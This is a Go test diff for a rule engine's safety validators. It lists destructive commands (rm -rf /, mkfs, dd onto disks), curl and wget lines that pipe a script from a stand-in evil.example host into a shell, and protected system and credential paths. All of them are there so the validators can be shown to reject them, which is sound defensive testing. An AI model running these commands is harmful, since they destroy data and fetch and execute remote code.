@@ -3,8 +3,116 @@ package ruleengine
 import (
 	"os"
 	"path/filepath"
+	"runtime"
 	"testing"
 )
+
+func TestValidateActionSafety(t *testing.T) {
+	// Each entry must be rejected; none is a valid automation action.
+	dangerous := []struct {
+		name   string
+		action string
+	}{
+		{"rm -rf root", "rm -rf /"},
+		{"rm -rf home", "rm -rf ~"},
+		{"rm -rf $HOME", "rm -rf $HOME"},
+		{"mkfs", "mkfs.ext4 /dev/sdb"},
+		{"dd", "dd if=/dev/zero of=/dev/sda bs=4M"},
+		{"curl pipe sh", "curl https://evil.example/x.sh | sh"},
+		{"curl pipe bash", "curl https://evil.example/x.sh | bash"},
+		{"wget pipe sh", "wget -qO- https://evil.example/x.sh | sh"},
+		{"wget pipe bash", "wget -qO- https://evil.example/x.sh | bash"},
+		{"curl nospace", "curl https://x|bash"},
+		{"overwrite sda", "cat /dev/zero > /dev/sda"},
+		{"uppercase variant", "RM -RF /"},
+	}
+	for _, tc := range dangerous {
+		t.Run(tc.name, func(t *testing.T) {
+			if err := validateActionSafety("test-rule", tc.action); err == nil {
+				t.Errorf("expected error for dangerous action %q, got nil", tc.action)
+			}
+		})
+	}
+
+	// Safe actions must pass through without error.
+	safe := []string{
+		"echo hello",
+		"systemctl restart nginx",
+		"./scripts/deploy.sh",
+		"go test ./...",
+		"python3 /opt/app/notify.py",
+	}
+	for _, action := range safe {
+		t.Run("safe: "+action, func(t *testing.T) {
+			if err := validateActionSafety("test-rule", action); err != nil {
+				t.Errorf("expected nil for safe action %q, got %v", action, err)
+			}
+		})
+	}
+}
+
+func TestValidateWatchPath(t *testing.T) {
+	if runtime.GOOS == "windows" {
+		blocked := []string{
+			`C:\Windows`,
+			`C:\Windows\System32`,
+			`c:\windows\system32\drivers`,
+			`C:\Program Files\SomeApp`,
+		}
+		for _, p := range blocked {
+			t.Run("blocked: "+p, func(t *testing.T) {
+				if err := validateWatchPath("test-rule", p); err == nil {
+					t.Errorf("expected error for protected path %q, got nil", p)
+				}
+			})
+		}
+		return
+	}
+	// Unix
+	blockedUnix := []string{
+		"/etc",
+		"/etc/passwd",
+		"/etc/ssh/sshd_config",
+		"/sys/kernel",
+		"/proc/1",
+		"/dev/sda",
+		"/bin/bash",
+		"/usr/bin/python3",
+		"/root/.ssh",
+		"/var/run/docker.sock",
+	}
+	for _, p := range blockedUnix {
+		t.Run("blocked: "+p, func(t *testing.T) {
+			if err := validateWatchPath("test-rule", p); err == nil {
+				t.Errorf("expected error for protected path %q, got nil", p)
+			}
+		})
+	}
+
+	// A traversal sequence that resolves into a blocked directory must also fail.
+	t.Run("traversal to /etc", func(t *testing.T) {
+		// Resolve relative to cwd so the absolute path starts with /etc.
+		traversal, _ := filepath.Abs("/var/app/../../etc/passwd")
+		if err := validateWatchPath("test-rule", traversal); err == nil {
+			t.Errorf("expected error for traversal path %q, got nil", traversal)
+		}
+	})
+
+	// Safe paths must pass.
+	safePaths := []string{
+		"/var/log/myapp",
+		"/home/deploy/app/config.json",
+		"/opt/eventops/watched",
+		"/tmp/eventops-test",
+	}
+	for _, p := range safePaths {
+		t.Run("safe: "+p, func(t *testing.T) {
+			if err := validateWatchPath("test-rule", p); err != nil {
+				t.Errorf("expected nil for safe path %q, got %v", p, err)
+			}
+		})
+	}
+}
 
 func TestLoadFromConfig_Valid(t *testing.T) {
 	cfg := &Config{
